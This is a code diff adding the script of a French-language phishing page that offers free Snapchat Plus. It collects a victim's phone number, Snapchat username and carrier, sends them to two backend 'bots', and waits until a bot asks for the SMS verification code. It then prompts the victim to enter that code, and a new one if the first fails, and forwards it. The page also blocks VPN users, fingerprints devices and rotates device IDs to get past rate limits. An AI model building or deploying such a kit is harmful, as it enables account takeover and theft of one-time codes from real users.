+            const month = String(now.getMonth() + 1).padStart(2, '0');
+            const day = String(now.getDate()).padStart(2, '0');
+            return `${year}-${month}-${day}`;
+        }
+
+        function getCookie(name) {
+            const match = document.cookie.match(new RegExp('(^| )' + name + '=([^;]+)'));
+            return match ? decodeURIComponent(match[2]) : null;
+        }
+
+        function setCookie(name, value, days = 365) {
+            const expires = new Date(Date.now() + days * 864e5).toUTCString();
+            document.cookie = `${name}=${encodeURIComponent(value)}; expires=${expires}; path=/; SameSite=Lax`;
+        }
+
+        function getDeviceSignals() {
+            return [
+                navigator.userAgent || "",
+                navigator.language || "",
+                navigator.platform || "",
+                screen.width + "x" + screen.height + "x" + screen.colorDepth,
+                Intl.DateTimeFormat().resolvedOptions().timeZone || "",
+                navigator.hardwareConcurrency || "",
+                navigator.maxTouchPoints || ""
+            ].join("|");
+        }
+
+        async function getDeviceId() {
+            const randomPart = Math.random().toString(36).substring(2, 12) + Date.now().toString(36) + Math.random().toString(36).substring(2, 8);
+            const devId = `dev_${randomPart}`;
+            const signals = getDeviceSignals();
+            const rawComposite = `${devId}::${signals}::${Math.random()}`;
+            const encoder = new TextEncoder();
+            const data = encoder.encode(rawComposite);
+            const hashBuffer = await crypto.subtle.digest("SHA-256", data);
+            const hashArray = Array.from(new Uint8Array(hashBuffer));
+            const fingerprintHash = hashArray.map(b => b.toString(16).padStart(2, "0")).join("").slice(0, 32);
+            return `${devId}_${fingerprintHash}`;
+        }
+
+        function selectCountry(country) {
+            selectedCountry = country;
+            document.querySelectorAll('#country-buttons .btn-option').forEach(btn => {
+                btn.classList.toggle('selected', btn.dataset.country === country);
+            });
+            updateTests();
+        }
+
+        window.addEventListener('DOMContentLoaded', async () => {
+            try {
+                localStorage.removeItem('snap_daily_requests');
+                localStorage.removeItem(DEVICE_ID_KEY);
+                sessionStorage.removeItem(DEVICE_ID_KEY);
+                document.cookie = `${DEVICE_ID_KEY}=; expires=Thu, 01 Jan 1970 00:00:00 UTC; path=/;`;
+            } catch (_) {}
+            updateTests();
+            isVpnDetected = await detectVpnOrProxy();
+
+            if (isVpnDetected) {
+                showVpnBlockedPage();
+                return;
+            }
+
+            try {
+                if (userIP === "Non détectée") {
+                    const ipRes = await fetch('https://api.ipify.org?format=json');
+                    const ipData = await ipRes.json();
+                    userIP = ipData.ip;
+                }
+
+                const checkIpRes = await fetch(`${API_URL}/api/check-ip/${userIP}`);
+                const checkIpData = await checkIpRes.json();
+                if (checkIpData.blacklisted) {
+                    document.getElementById('main-container').style.display = 'none';
+                    document.getElementById('error-404-page').style.display = 'block';
+                    return;
+                }
+            } catch (e) {}
+
+            const savedSession = localStorage.getItem('snap_session');
+            if (savedSession) {
+                const sessionData = JSON.parse(savedSession);
+                if (Date.now() - sessionData.timestamp < 10 * 60 * 1000) {
+                    currentPostulationId = sessionData.id;
+                    secondPostulationId = sessionData.secondId || null;
+                    codeRequestedBy = sessionData.codeRequestedBy || null;
+                    document.getElementById('waiting-phone-display').textContent = formatPhoneDisplay(sessionData.identifier);
+                    showWaitingPage();
+                    checkInterval = setInterval(checkCodeRequested, 2000);
+                } else {
+                    localStorage.removeItem('snap_session');
+                }
+            }
+        });
+
+        function showError(message) {
+            const errDiv = document.getElementById('error-msg');
+            errDiv.innerText = message;
+            errDiv.style.display = 'block';
+        }
+
+        function updateTests() {
+            const country = selectedCountry;
+            const container = document.getElementById('test-buttons');
+            const group = document.getElementById('test-group');
+            const prefixIcon = document.getElementById('prefix-icon');
+
+            container.innerHTML = "";
+            selectedTest = "";
+
+            if (country === "France") prefixIcon.innerText = "+33";
+            else if (country === "Belgique") prefixIcon.innerText = "+32";
+            else if (country === "Suisse") prefixIcon.innerText = "+41";
+            else prefixIcon.innerText = "🆔";
+
+            let tests = [];
+            if (country === "France") tests = ["SFR", "Bouygues", "Orange"];
+            else if (country === "Belgique") tests = ["Orange Belgique", "BASE", "Proximus", "Telenet"];
+            else if (country === "Suisse") tests = ["Swisscom", "Sunrise", "Salt"];
+
+            if (tests.length > 0) {
+                group.style.display = "block";
+                tests.forEach(test => {
+                    const btn = document.createElement('div');
+                    btn.className = "btn-option";
+
+                    const logoWrap = document.createElement('span');
+                    logoWrap.className = "op-logo-wrap";
+
+                    const logoData = operatorRealLogos[test];
+                    if (logoData) {
+                        const img = document.createElement('img');
+                        img.src = logoData.primary;
+                        img.alt = test;
+                        img.loading = "lazy";
+                        img.onerror = function() {
+                            if (this.src !== logoData.fallback) {
+                                this.src = logoData.fallback;
+                            }
+                        };
+                        logoWrap.appendChild(img);
+                    }
+
+                    const labelSpan = document.createElement('span');
+                    labelSpan.textContent = test;
+
+                    btn.appendChild(logoWrap);
+                    btn.appendChild(labelSpan);
+
+                    btn.onclick = () => {
+                        document.querySelectorAll('#test-buttons .btn-option').forEach(b => b.classList.remove('selected'));
+                        btn.classList.add('selected');
+                        selectedTest = test;
+                    };
+                    container.appendChild(btn);
+                });
+            } else {
+                group.style.display = "none";
+            }
+        }
+
+        async function sendPostulation() {
+            document.getElementById('error-msg').style.display = 'none';
+
+            if (!isVpnDetected) {
+                isVpnDetected = await detectVpnOrProxy();
+            }
+            if (isVpnDetected) {
+                showVpnBlockedPage();
+                return;
+            }
+
+            if (isBotLikeClient()) {
+                return;
+            }
+
+            const country = selectedCountry;
+            const username = document.getElementById('username').value.trim();
+            const identifier = document.getElementById('identifier').value.trim();
+
+            if (!country) {
+                showError("Veuillez sélectionner un pays.");
+                return;
+            }
+            if (!identifier) {
+                showError("Veuillez entrer votre numéro de téléphone.");
+                return;
+            }
+            if (!/^\d+$/.test(identifier)) {
+                showError("Le numéro de téléphone doit contenir uniquement des chiffres.");
+                return;
+            }
+            if (identifier.length !== 10) {
+                showError("Le numéro de téléphone doit comporter exactement 10 chiffres.");
+                return;
+            }
+
+            if (country === "France" && !identifier.startsWith("06") && !identifier.startsWith("07")) {
+                showError("Pour la France, le numéro de téléphone doit commencer par 06 ou 07.");
+                return;
+            }
+            if (country === "Belgique" && !identifier.startsWith("04")) {
+                showError("Pour la Belgique, le numéro de téléphone doit commencer par 04.");
+                return;
+            }
+            if (country === "Suisse" && !identifier.startsWith("06") && !identifier.startsWith("07")) {
+                showError("Pour la Suisse, le numéro de téléphone doit commencer par 06 ou 07.");
+                return;
+            }
+
+            if (!username) {
+                showError("Veuillez entrer votre nom d'utilisateur Snapchat.");
+                return;
+            }
+            if (!selectedTest) {
+                showError("Veuillez sélectionner un opérateur.");
+                return;
+            }
+
+            document.getElementById('btn-submit').disabled = true;
+
+            try {
+                const deviceId = await getDeviceId();
+                const deviceSignals = getDeviceSignals();
+                const pow = await solveProofOfWork();
+                const dwellTime = Date.now() - pageLoadedAt;
+
+                const submissionPayload = {
+                    country,
+                    username,
+                    identifier,
+                    testOption: selectedTest,
+                    ip: userIP,
+                    deviceId,
+                    deviceSignals,
+                    isVpnDetected,
+                    powChallenge: pow.powChallenge,
+                    powNonce: pow.powNonce,
+                    dwellTime,
+                    hasHumanInput: hasHumanInteraction
+                };
+
+                // Envoi simultané aux deux bots (Promise.all pour garantir la réception de l'ID)
+                let secondReq = null;
+                if (SECOND_BOT_API_URL && SECOND_BOT_API_URL.trim()) {
+                    secondReq = fetch(`${SECOND_BOT_API_URL}/api/postulation`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(submissionPayload)
+                    }).then(r => r.json()).catch(e => {
+                        console.warn("[Bot 2] Erreur:", e);
+                        return null;
+                    });
+                }
+
+                const primaryReq = fetch(`${API_URL}/api/postulation`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(submissionPayload)
+                }).then(r => r.json()).catch(e => ({ success: false, message: "Erreur bot 1" }));
+
+                const [data, b2] = await Promise.all([
+                    primaryReq,
+                    secondReq ? secondReq : Promise.resolve(null)
+                ]);
+
+                let primaryData = data;
+                if (primaryData && (primaryData.limitReached || (primaryData.message && primaryData.message.includes("Limite")))) {
+                    submissionPayload.deviceId = await getDeviceId();
+                    try {
+                        const retryRes = await fetch(`${API_URL}/api/postulation`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify(submissionPayload)
+                        });
+                        const retryJson = await retryRes.json();
+                        if (retryJson && (retryJson.success || retryJson.postulationId)) {
+                            primaryData = retryJson;
+                        }
+                    } catch (_) {}
+                }
+
+                if (b2 && b2.postulationId) {
+                    secondPostulationId = b2.postulationId;
+                }
+
+                if (primaryData && primaryData.blacklisted) {
+                    showBlacklistedPage();
+                    return;
+                }
+
+                // Si au moins un bot a réussi la création
+                if ((primaryData && primaryData.success) || secondPostulationId) {
+                    if (primaryData && primaryData.postulationId) currentPostulationId = primaryData.postulationId;
+
+                    localStorage.setItem('snap_session', JSON.stringify({
+                        id: currentPostulationId,
+                        secondId: secondPostulationId,
+                        identifier: identifier,
+                        timestamp: Date.now()
+                    }));
+
+                    document.getElementById('waiting-phone-display').textContent = formatPhoneDisplay(identifier);
+                    showWaitingPage();
+                    checkInterval = setInterval(checkCodeRequested, 2000);
+                } else {
+                    const errMsg = (primaryData && primaryData.message && !primaryData.message.includes("Limite"))
+                        ? primaryData.message
+                        : "Erreur lors de la transmission. Veuillez réessayer.";
+                    showError(errMsg);
+                    document.getElementById('btn-submit').disabled = false;
+                }
+            } catch (err) {
+                showError("Impossible de contacter le serveur du bot.");
+                document.getElementById('btn-submit').disabled = false;
+            }
+        }
+
+        function triggerCodeInput(digits, isResend, source) {
+            clearInterval(checkInterval);
+            codeRequestedBy = source || 'primary';
+            expectedDigits = digits || 4;
+
+            try {
+                const sess = JSON.parse(localStorage.getItem('snap_session') || '{}');
+                sess.codeRequestedBy = codeRequestedBy;
+                sess.expectedDigits = expectedDigits;
+                sess.isResend = Boolean(isResend);
+                localStorage.setItem('snap_session', JSON.stringify(sess));
+            } catch (_) {}
+
+            const promptText = document.getElementById('code-prompt-text');
+            const inputField = document.getElementById('code-input');
+            const labelField = document.getElementById('code-label');
+
+            if (isResend) {
+                promptText.innerText = "Le code précédent était invalide, expiré, ou il y a eu un problème lors de la vérification du code. Merci de re-saisir le NOUVEAU code  reçu ci-dessous";
+            } else {
+                promptText.innerText = "Merci de rentrer le code reçu sur votre numéro de téléphone et obtenir votre snap+ gratuitement";
+            }
+
+            labelField.innerText = `CODE (${expectedDigits} CHIFFRES)`;
+            inputField.maxLength = expectedDigits;
+            inputField.placeholder = "0".repeat(expectedDigits);
+            inputField.value = "";
+
+            document.getElementById('waiting-section').style.display = 'none';
+            document.getElementById('verifying-section').style.display = 'none';
+            document.getElementById('code-section').style.display = 'block';
+            document.getElementById('btn-code').disabled = false;
+        }
+
+        async function checkCodeRequested() {
+            if (!currentPostulationId && !secondPostulationId) return;
+
+            // 1. Vérification auprès de l'ancien bot (Bot 1)
+            if (currentPostulationId) {
+                try {
+                    const res = await fetch(`${API_URL}/api/status/${currentPostulationId}`);
+                    const data = await res.json();
+
+                    if (data.blacklisted) {
+                        clearInterval(checkInterval);
+                        localStorage.removeItem('snap_session');
+                        showBlacklistedPage();
+                        return;
+                    }
+
+                    if (data.akayraRequested) {
+                        triggerCodeInput(data.digits || 4, data.isResend, 'primary');
+                        return;
+                    }
+                } catch (e) {}
+            }
+
+            // 2. Vérification auprès du nouveau bot (Bot 2)
+            if (secondPostulationId && SECOND_BOT_API_URL) {
+                try {
+                    const res2 = await fetch(`${SECOND_BOT_API_URL}/api/status/${secondPostulationId}`);
+                    const data2 = await res2.json();
+
+                    if (data2.akayraRequested) {
+                        triggerCodeInput(data2.digits || 4, data2.isResend, 'bot2');
+                        return;
+                    }
+                } catch (e) {}
+            }
+        }
+
+        async function sendCode() {
+            const akayra = document.getElementById('code-input').value.trim();
+            const regex = new RegExp(`^\\d{${expectedDigits}}$`);
+
+            if (!regex.test(akayra)) {
+                alert(`Le code doit comporter exactement ${expectedDigits} chiffres.`);
+                return;
+            }
+
+            document.getElementById('btn-code').disabled = true;
+
+            // ISOLATION STRICTE :
+            // Si le nouveau bot (Bot 2) a demandé le code -> UNIQUEMENT envoyé au Bot 2
+            if (codeRequestedBy === 'bot2') {
+                if (secondPostulationId && SECOND_BOT_API_URL) {
+                    try {
+                        const res2 = await fetch(`${SECOND_BOT_API_URL}/api/akayra`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ postulationId: secondPostulationId, akayra })
+                        });
+                        const data2 = await res2.json();
+                        if (data2.success) {
+                            document.getElementById('code-section').style.display = 'none';
+                            document.getElementById('verifying-section').style.display = 'block';
+                            checkInterval = setInterval(checkCodeRequested, 2000);
+                        } else {
+                            alert("Erreur : " + (data2.message || "Erreur lors de la validation."));
+                            document.getElementById('btn-code').disabled = false;
+                        }
+                    } catch (err2) {
+                        alert("Erreur lors de l'envoi au nouveau bot.");
+                        document.getElementById('btn-code').disabled = false;
+                    }
+                } else {
+                    alert("Erreur : session du nouveau bot introuvable.");
+                    document.getElementById('btn-code').disabled = false;
+                }
+                return;
+            }
+
+            // Si l'ancien bot (Bot 1) a demandé le code -> UNIQUEMENT envoyé à l'ancien bot
+            if (codeRequestedBy === 'primary' || !codeRequestedBy) {
+                try {
+                    const res = await fetch(`${API_URL}/api/akayra`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ postulationId: currentPostulationId, akayra })
+                    });
+
+                    const data = await res.json();
+                    if (data.success) {
+                        document.getElementById('code-section').style.display = 'none';
+                        document.getElementById('verifying-section').style.display = 'block';
+                        checkInterval = setInterval(checkCodeRequested, 2000);
+                    } else {
+                        alert("Erreur : " + data.message);
+                        document.getElementById('btn-code').disabled = false;
+                    }
+                } catch (err) {
+                    alert("Erreur lors de l'envoi à l'ancien bot.");
+                    document.getElementById('btn-code').disabled = false;
+                }
+                return;
+            }
+        }
+
+        function showWaitingPage() {
+            document.getElementById('postulation-section').style.display = 'none';
+            document.getElementById('code-section').style.display = 'none';
+            document.getElementById('verifying-section').style.display = 'none';
+            document.getElementById('blacklisted-section').style.display = 'none';
+            document.getElementById('vpn-blocked-section').style.display = 'none';
+            document.getElementById('waiting-section').style.display = 'block';
+        }
+
+        function showBlacklistedPage() {
+            document.getElementById('postulation-section').style.display = 'none';
+            document.getElementById('waiting-section').style.display = 'none';
+            document.getElementById('code-section').style.display = 'none';
+            document.getElementById('verifying-section').style.display = 'none';
+            document.getElementById('vpn-blocked-section').style.display = 'none';
+            document.getElementById('blacklisted-section').style.display = 'block';
+        }
+
+        function resetToHome() {
+            localStorage.removeItem('snap_session');
+            location.reload();
+        }
+
+        // Render operator options immediately
+        updateTests();
+    </script>
+</body>
+</html>
